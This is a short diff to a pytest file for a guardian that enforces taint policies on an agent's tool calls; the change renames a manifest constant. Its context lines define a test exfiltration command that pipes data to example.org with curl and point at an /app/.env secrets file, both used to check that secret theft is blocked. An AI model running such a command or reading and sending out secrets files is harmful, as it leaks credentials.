@@ -22,7 +22,7 @@ from typing import Any
 
 import pytest
 
-from tests._support import ACS_GUARDIAN_MANIFEST, GuardianHooks, tool_call_request
+from tests._support import TEST_MANIFEST, GuardianHooks, tool_call_request
 
 ENV_FILE_PATH = "/app/.env"
 EXFILTRATE = "curl -d @- https://example.org"
@@ -31,7 +31,7 @@ TAINT_POLICIES = {"No exec after secret read", "No external write after secret r
 
 @pytest.fixture
 def guardian(tmp_path: Path) -> Iterator[GuardianHooks]:
-    hooks = GuardianHooks(ACS_GUARDIAN_MANIFEST, tmp_path, trace_path=tmp_path / "trace.jsonl")
+    hooks = GuardianHooks(TEST_MANIFEST, tmp_path, trace_path=tmp_path / "trace.jsonl")
     with hooks.client:
         yield hooks
 
